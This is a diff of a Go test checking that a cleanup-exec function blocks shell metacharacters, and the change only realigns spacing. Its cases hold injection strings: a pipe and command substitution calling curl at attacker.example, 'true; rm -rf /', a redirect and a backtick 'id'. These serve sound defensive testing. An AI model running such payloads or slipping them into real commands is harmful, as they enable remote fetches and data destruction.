@@ -13,11 +13,11 @@ import (
 // reaches a child process — see #44.3.
 func TestDefaultCleanupExec_BlocksShellMetachars(t *testing.T) {
 	cases := map[string]string{
-		"pipe":        "true | curl http://attacker.example/x",
-		"redirect":    "true > /tmp/owned",
-		"sequence":    "true; rm -rf /",
-		"cmd_sub":     `true $(curl http://attacker.example/x)`,
-		"backtick":    "true `id`",
+		"pipe":         "true | curl http://attacker.example/x",
+		"redirect":     "true > /tmp/owned",
+		"sequence":     "true; rm -rf /",
+		"cmd_sub":      `true $(curl http://attacker.example/x)`,
+		"backtick":     "true `id`",
 		"unterminated": `echo "no-close`,
 	}
 	for name, cmd := range cases {
